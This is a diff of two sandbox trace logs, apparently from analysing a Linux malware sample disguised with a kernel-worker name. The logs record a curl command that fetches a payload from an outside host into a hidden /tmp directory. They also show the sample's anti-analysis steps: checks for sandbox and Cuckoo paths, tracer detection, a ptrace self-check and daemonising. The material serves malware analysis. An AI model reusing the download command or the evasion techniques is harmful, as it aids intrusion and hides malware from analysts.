@@ -1,4 +1,4 @@
-V102GB INT 1141591 T Sat Jan  2 02:49:40 2027
+V102GB INT 1141591 T Sat Jan  2 02:49:52 2027
 DL 
 SAMPLE 7804781 f851e5103689671e2f8d86f368bacf22bfa662279d08f61ea1303eb4e1bb503d OK True
 ELF type 3 entry 0x1d5f
@@ -7,126 +7,121 @@ PS 5     2 kworker/0:0H    [kworker/0:0H]
  1344     2 kworker/1:1H    [kworker/1:1H]
  1345     2 kworker/0:1H    [kworker/0:1H]
  6192     2 kworker/1:0     [kworker/1:0]
- 6417  6375 sh              /bin/sh -c curl -s -m 240 -o /tmp/.w96old2-1114495/s.bin https://ddoo.tmptmptmpdd222.com:2083/a89x2bon5wr1o6rx7nbrlm7qbn/kworker-u8-ac0e; echo RC=$?
- 6426  6417 curl            curl -s -m 240 -o /tmp/.w96old2-1114495/s.bin https://ddoo.tmptmptmpdd222.com:2083/a89x2bon5wr1o6rx7nbrlm7qbn/kworker-u8-ac0e
-16305     2 kworker/u4:2    [kworker/u4:2]
-18167     2 kworker/1:1     [kworker/1:1]
-18173     2 kworker/0:2     [kworker/0:2]
-22395     2 kworker/u4:1    [kworker/u4:1]
-23866     2 kworker/1:2     [kworker/1:2]
-28136     2 kworker/1:3     [kworker/1:3]
-28469
-STOP1 4991 WSTOP True SIG 19 PID 6500
+ 7293  7266 sh              /bin/sh -c curl -s -m 240 -o /tmp/.w96old2-1114495/s.bin https://ddoo.tmptmptmpdd222.com:2083/a89x2bon5wr1o6rx7nbrlm7qbn/kworker-u8-ac0e; echo RC=$?
+ 7298  7261 sh              /bin/sh -c curl -s -m 240 -o /tmp/.w96old2-1114495/s.bin https://ddoo.tmptmptmpdd222.com:2083/a89x2bon5wr1o6rx7nbrlm7qbn/kworker-u8-ac0e; echo RC=$?
+ 7302  7293 curl            curl -s -m 240 -o /tmp/.w96old2-1114495/s.bin https://ddoo.tmptmptmpdd222.com:2083/a89x2bon5wr1o6rx7nbrlm7qbn/kworker-u8-ac0e
+ 7309  7298 curl            curl -s -m 240 -o /tmp/.w96old2-1114495/s.bin https://
+STOP1 4991 WSTOP True SIG 19 PID 7580
 SETOPT 0 ERRNO 0
 PSYC 0 ERRNO 0
-EXIT pid 6500 code 0 t 0.34
-EXIT pid 6531 code 0 t 0.458
-EXIT pid 6583 code 0 t 1.234
-GATE_STEP_ON pid=6538 rip=0x7fb2dc457f1bL t=1.237
-EXIT pid 6538 code 0 t 1.621
-ECHILD t 1.621 alive False
-GATEEND gforced=0 gmode=1 gacc=0 gsaw=1 gst=0 gbase=0x7fb2dc454000
-TOTAL 70
-PIDS [6500, 6531, 6538, 6583]
+EXIT pid 7580 code 0 t 0.274
+EXIT pid 7595 code 0 t 0.344
+EXIT pid 7632 code 0 t 0.954
+GATE_STEP_ON pid=7601 rip=0x7f67fde61f1bL t=0.957
+EXIT pid 7601 code 0 t 1.097
+ECHILD t 1.097 alive False
+GATEEND gforced=0 gmode=1 gacc=0 gsaw=1 gst=0 gbase=0x7f67fde5e000
+TOTAL 69
+PIDS [7580, 7595, 7601, 7632]
 SPOOFN 3
-SP SPOOF pid=6538 nr=open path=/proc/self/status -> /tmp/.k9r-st-1141591 rsp=140734853030496
-SP STATUSRD pid=6538 fd=3 n=1209 snip='TracerPid:\t0\nUid:\t0\t0\t0\t0\n'
-SP PTRACE_SPOOF pid=6583 req=0 pidarg=0
-S 6500 0.153 open(/tmp/.tmp/.cache-c2t-1141591/out.log) = 3
-S 6500 0.175 dup2(old=3 new=1) = 1
-S 6500 0.191 dup2(old=3 new=2) = 2
-S 6500 0.214 close() = 0
-S 6500 0.229 execve(/tmp/.kworker-u8-ac0e) = 0
-S 6500 0.236 open(/proc/self/environ) = 3
-S 6500 0.256 read(fd=3 /proc/self/environ n=4095) = 157 data='LANG=C.UTF-8\x00SHELL=/bin/bash\x00LOGNAME=root\x00USER=root\x00HOME=/tmp/.tmp/.cache-c2t-1141591/home\x00PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin\x00'
-S 6500 0.276 read(fd=3 /proc/self/environ n=4095) = 0
-S 6500 0.28 close() = 0
-S 6500 0.293 open(/proc/self/environ) = 3
-S 6500 0.298 read(fd=3 /proc/self/environ n=4095) = 157 data='LANG=C.UTF-8\x00SHELL=/bin/bash\x00LOGNAME=root\x00USER=root\x00HOME=/tmp/.tmp/.cache-c2t-1141591/home\x00PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin\x00'
-S 6500 0.302 read(fd=3 /proc/self/environ n=4095) = 0
-S 6500 0.306 close() = 0
-S 6500 0.311 getppid() = 6227
-S 6500 0.315 open(/proc/self/environ) = 3
-S 6500 0.319 read(fd=3 /proc/self/environ n=4095) = 157 data='LANG=C.UTF-8\x00SHELL=/bin/bash\x00LOGNAME=root\x00USER=root\x00HOME=/tmp/.tmp/.cache-c2t-1141591/home\x00PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin\x00'
-S 6500 0.325 read(fd=3 /proc/self/environ n=4095) = 0
-S 6500 0.33 close() = 0
-S 6500 0.336 fork() = 6531
-S 6531 0.411 setsid() = 6531
-S 6531 0.436 fork() = 6538
-S 6538 0.523 open(/dev/null) = 3
-S 6538 0.527 dup2(old=3 new=0) = 0
-S 6538 0.548 dup2(old=3 new=1) = 1
-S 6538 0.571 dup2(old=3 new=2) = 2
-S 6538 0.594 close() = 0
-S 6538 0.607 readlinkat(/proc/self/exe) = 21
-S 6538 0.628 open(/proc/self/environ) = 3
-S 6538 0.643 read(fd=3 /proc/self/environ n=4095) = 157 data='LANG=C.UTF-8\x00SHELL=/bin/bash\x00LOGNAME=root\x00USER=root\x00HOME=/tmp/.tmp/.cache-c2t-1141591/home\x00PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin\x00'
-S 6538 0.663 read(fd=3 /proc/self/environ n=4095) = 0
-S 6538 0.678 close() = 0
-S 6538 0.699 open(/proc/self/status) = 3
-S 6538 0.723 read(fd=3 /proc/self/status n=4095) = 1209 data='Name:\t.kworker-u8-ac0\nUmask:\t0022\nState:\tR (running)\nTgid:\t6538\nNgid:\t0\nPid:\t6538\nPPid:\t1\nTracerPid:\t0\nUid:\t0\t0\t0\t0\nGid:\t0\t0\t0\t0\nFDSize:\t64\nGroups:\t0 \nVmPeak:\t     168
-S 6538 0.735 close() = 0
-S 6538 0.748 access(/sandbox) = -2 ret=-2
-S 6538 0.769 access(/cuckoo) = -2 ret=-2
-S 6538 0.792 access(/home/cuckoo) = -2 ret=-2
-S 6538 0.806 access(/tmp/cuckoo) = -2 ret=-2
-S 6538 0.903 nanosleep('\x00\x00\x00\x00\x00\x00\x00\x00@B\x0f\x00\x00\x00\x00\x00') = 0
-S 6538 0.96 nanosleep('\x00\x00\x00\x00\x00\x00\x00\x00@B\x0f\x00\x00\x00\x00\x00') = 0
-S 6538 1.024 fork() = 6583
-S 6538 1.266 access(/opt/sandbox) = -2 ret=-2
-S 6538 1.288 access(/home/sandbox) = -2 ret=-2
-S 6538 1.31 access(/tmp/sandbox) = -2 ret=-2
-S 6538 1.324 open(/proc/meminfo) = 3
-S 6538 1.346 read(fd=3 /proc/meminfo n=1023) = 1023 data='MemTotal:        3880392 kB\nMemFree:         1638208 kB\nMemAvailable:    2098980 kB\nBuffers:               0 kB\nCached:           820100 kB\nSwapCached:            0 kB\nActive:          1697464 kB\
-S 6538 1.368 close() = 0
-S 6538 1.39 open(/proc) = 3
-S 6538 1.515 close() = 0
-S 6538 1.553 socket(dom=1 type=524289) = 3
-S 6538 1.577 bind(fd=3) = -98
-S 6538 1.599 close() = 0
+SP SPOOF pid=7601 nr=open path=/proc/self/status -> /tmp/.k9r-st-1141591 rsp=140724139952224
+SP STATUSRD pid=7601 fd=3 n=1209 snip='TracerPid:\t0\nUid:\t0\t0\t0\t0\n'
+SP PTRACE_SPOOF pid=7632 req=0 pidarg=0
+S 7580 0.103 open(/tmp/.tmp/.cache-c2t-1141591/out.log) = 3
+S 7580 0.117 dup2(old=3 new=1) = 1
+S 7580 0.132 dup2(old=3 new=2) = 2
+S 7580 0.139 close() = 0
+S 7580 0.144 execve(/tmp/.kworker-u8-ac0e) = 0
+S 7580 0.151 open(/proc/self/environ) = 3
+S 7580 0.155 read(fd=3 /proc/self/environ n=4095) = 157 data='LANG=C.UTF-8\x00SHELL=/bin/bash\x00LOGNAME=root\x00USER=root\x00HOME=/tmp/.tmp/.cache-c2t-1141591/home\x00PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin\x00'
+S 7580 0.16 read(fd=3 /proc/self/environ n=4095) = 0
+S 7580 0.164 close() = 0
+S 7580 0.177 open(/proc/self/environ) = 3
+S 7580 0.182 read(fd=3 /proc/self/environ n=4095) = 157 data='LANG=C.UTF-8\x00SHELL=/bin/bash\x00LOGNAME=root\x00USER=root\x00HOME=/tmp/.tmp/.cache-c2t-1141591/home\x00PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin\x00'
+S 7580 0.186 read(fd=3 /proc/self/environ n=4095) = 0
+S 7580 0.19 close() = 0
+S 7580 0.194 getppid() = 7172
+S 7580 0.199 open(/proc/self/environ) = 3
+S 7580 0.203 read(fd=3 /proc/self/environ n=4095) = 157 data='LANG=C.UTF-8\x00SHELL=/bin/bash\x00LOGNAME=root\x00USER=root\x00HOME=/tmp/.tmp/.cache-c2t-1141591/home\x00PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin\x00'
+S 7580 0.211 read(fd=3 /proc/self/environ n=4095) = 0
+S 7580 0.235 close() = 0
+S 7580 0.269 fork() = 7595
+S 7595 0.324 setsid() = 7595
+S 7595 0.33 fork() = 7601
+S 7601 0.413 open(/dev/null) = 3
+S 7601 0.43 dup2(old=3 new=0) = 0
+S 7601 0.435 dup2(old=3 new=1) = 1
+S 7601 0.448 dup2(old=3 new=2) = 2
+S 7601 0.452 close() = 0
+S 7601 0.457 readlinkat(/proc/self/exe) = 21
+S 7601 0.47 open(/proc/self/environ) = 3
+S 7601 0.475 read(fd=3 /proc/self/environ n=4095) = 157 data='LANG=C.UTF-8\x00SHELL=/bin/bash\x00LOGNAME=root\x00USER=root\x00HOME=/tmp/.tmp/.cache-c2t-1141591/home\x00PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin\x00'
+S 7601 0.494 read(fd=3 /proc/self/environ n=4095) = 0
+S 7601 0.499 close() = 0
+S 7601 0.513 open(/proc/self/status) = 3
+S 7601 0.517 read(fd=3 /proc/self/status n=4095) = 1209 data='Name:\t.kworker-u8-ac0\nUmask:\t0022\nState:\tR (running)\nTgid:\t7601\nNgid:\t0\nPid:\t7601\nPPid:\t1\nTracerPid:\t0\nUid:\t0\t0\t0\t0\nGid:\t0\t0\t0\t0\nFDSize:\t64\nGroups:\t0 \nVmPeak:\t     168
+S 7601 0.522 close() = 0
+S 7601 0.557 access(/sandbox) = -2 ret=-2
+S 7601 0.578 access(/cuckoo) = -2 ret=-2
+S 7601 0.598 access(/home/cuckoo) = -2 ret=-2
+S 7601 0.612 access(/tmp/cuckoo) = -2 ret=-2
+S 7601 0.664 nanosleep('\x00\x00\x00\x00\x00\x00\x00\x00@B\x0f\x00\x00\x00\x00\x00') = 0
+S 7601 0.701 nanosleep('\x00\x00\x00\x00\x00\x00\x00\x00@B\x0f\x00\x00\x00\x00\x00') = 0
+S 7601 0.741 fork() = 7632
+S 7601 0.98 access(/opt/sandbox) = -2 ret=-2
+S 7601 0.984 access(/home/sandbox) = -2 ret=-2
+S 7601 0.999 access(/tmp/sandbox) = -2 ret=-2
+S 7601 1.014 open(/proc/meminfo) = 3
+S 7601 1.029 read(fd=3 /proc/meminfo n=1023) = 1023 data='MemTotal:        3880392 kB\nMemFree:         1634264 kB\nMemAvailable:    2088476 kB\nBuffers:               0 kB\nCached:           813092 kB\nSwapCached:            0 kB\nActive:          1708488 kB\
+S 7601 1.043 close() = 0
+S 7601 1.047 open(/proc) = 3
+S 7601 1.073 close() = 0
+S 7601 1.084 socket(dom=1 type=524289) = 3
+S 7601 1.088 bind(fd=3) = -98
+S 7601 1.093 close() = 0
 SHOWN 52 OF 52
 LAST40
-L 6538 open(/proc/self/environ) = 3
-L 6538 read(fd=3 /proc/self/environ n=4095) = 157 data='LANG=C.UTF-8\x00SHELL=/bin/bash\x00LOGNAME=root\x00USER=root\x00HOME=/tmp/.tmp/.cache-c2t-1141591/home\x00PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin\x00'
-L 6538 read(fd=3 /proc/self/environ n=4095) = 0
-L 6538 close() = 0
-L 6538 open(/proc/self/status) = 3
-L 6538 read(fd=3 /proc/self/status n=4095) = 1209 data='Name:\t.kworker-u8-ac0\nUmask:\t0022\nState:\tR (running)\nTgid:\t6538\nNgid:\t0\nPid:\t6538\nPPid:\t1\nTracerPid:\t0\nUid:\t0\t0\t0\t0\nGid:\t0\t0\t0\t0\nFDSize:\t64\nGroups:\t0 \nVmPeak:\t     168 kB\nV
-L 6538 close() = 0
-L 6538 access(/sandbox) = -2 ret=-2
-L 6538 access(/cuckoo) = -2 ret=-2
-L 6538 access(/home/cuckoo) = -2 ret=-2
-L 6538 access(/tmp/cuckoo) = -2 ret=-2
-L 6538 sys228() = 0
-L 6538 sys228() = 0
-L 6538 nanosleep('\x00\x00\x00\x00\x00\x00\x00\x00@B\x0f\x00\x00\x00\x00\x00') = 0
-L 6538 sys228() = 0
-L 6538 sys228() = 0
-L 6538 nanosleep('\x00\x00\x00\x00\x00\x00\x00\x00@B\x0f\x00\x00\x00\x00\x00') = 0
-L 6538 sys228() = 0
-L 6538 sys228() = 0
-L 6538 fork() = 6583
-L 6583 ptrace(req=0 pid=0 addr=0) = 0 SPOOFED
-L 6538 wait4(pid=6583) = 6583
-L 6538 access(/opt/sandbox) = -2 ret=-2
-L 6538 access(/home/sandbox) = -2 ret=-2
-L 6538 access(/tmp/sandbox) = -2 ret=-2
-L 6538 open(/proc/meminfo) = 3
-L 6538 read(fd=3 /proc/meminfo n=1023) = 1023 data='MemTotal:        3880392 kB\nMemFree:         1638208 kB\nMemAvailable:    2098980 kB\nBuffers:               0 kB\nCached:           820100 kB\nSwapCached:            0 kB\nActive:          1697464 kB\nInact
-L 6538 close() = 0
-L 6538 open(/proc) = 3
-L 6538 getdents64() = 2040
-L 6538 getdents64() = 2040
-L 6538 getdents64() = 2040
-L 6538 getdents64() = 2032
-L 6538 getdents64() = 64
-L 6538 getdents64() = 0
-L 6538 close() = 0
-L 6538 sys102() = 0
-L 6538 socket(dom=1 type=524289) = 3
-L 6538 bind(fd=3) = -98
-L 6538 close() = 0
-RC 0 TMO False DUR 1.622
+L 7601 readlinkat(/proc/self/exe) = 21
+L 7601 open(/proc/self/environ) = 3
+L 7601 read(fd=3 /proc/self/environ n=4095) = 157 data='LANG=C.UTF-8\x00SHELL=/bin/bash\x00LOGNAME=root\x00USER=root\x00HOME=/tmp/.tmp/.cache-c2t-1141591/home\x00PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin\x00'
+L 7601 read(fd=3 /proc/self/environ n=4095) = 0
+L 7601 close() = 0
+L 7601 open(/proc/self/status) = 3
+L 7601 read(fd=3 /proc/self/status n=4095) = 1209 data='Name:\t.kworker-u8-ac0\nUmask:\t0022\nState:\tR (running)\nTgid:\t7601\nNgid:\t0\nPid:\t7601\nPPid:\t1\nTracerPid:\t0\nUid:\t0\t0\t0\t0\nGid:\t0\t0\t0\t0\nFDSize:\t64\nGroups:\t0 \nVmPeak:\t     168 kB\nV
+L 7601 close() = 0
+L 7601 access(/sandbox) = -2 ret=-2
+L 7601 access(/cuckoo) = -2 ret=-2
+L 7601 access(/home/cuckoo) = -2 ret=-2
+L 7601 access(/tmp/cuckoo) = -2 ret=-2
+L 7601 sys228() = 0
+L 7601 sys228() = 0
+L 7601 nanosleep('\x00\x00\x00\x00\x00\x00\x00\x00@B\x0f\x00\x00\x00\x00\x00') = 0
+L 7601 sys228() = 0
+L 7601 sys228() = 0
+L 7601 nanosleep('\x00\x00\x00\x00\x00\x00\x00\x00@B\x0f\x00\x00\x00\x00\x00') = 0
+L 7601 sys228() = 0
+L 7601 sys228() = 0
+L 7601 fork() = 7632
+L 7632 ptrace(req=0 pid=0 addr=0) = 0 SPOOFED
+L 7601 wait4(pid=7632) = 7632
+L 7601 access(/opt/sandbox) = -2 ret=-2
+L 7601 access(/home/sandbox) = -2 ret=-2
+L 7601 access(/tmp/sandbox) = -2 ret=-2
+L 7601 open(/proc/meminfo) = 3
+L 7601 read(fd=3 /proc/meminfo n=1023) = 1023 data='MemTotal:        3880392 kB\nMemFree:         1634264 kB\nMemAvailable:    2088476 kB\nBuffers:               0 kB\nCached:           813092 kB\nSwapCached:            0 kB\nActive:          1708488 kB\nInact
+L 7601 close() = 0
+L 7601 open(/proc) = 3
+L 7601 getdents64() = 2040
+L 7601 getdents64() = 2040
+L 7601 getdents64() = 2040
+L 7601 getdents64() = 1936
+L 7601 getdents64() = 0
+L 7601 close() = 0
+L 7601 sys102() = 0
+L 7601 socket(dom=1 type=524289) = 3
+L 7601 bind(fd=3) = -98
+L 7601 close() = 0
+RC 0 TMO False DUR 1.098
 OUTLOG ''
 DONE
 ** WARNING: connection is not using a post-quantum key exchange algorithm.
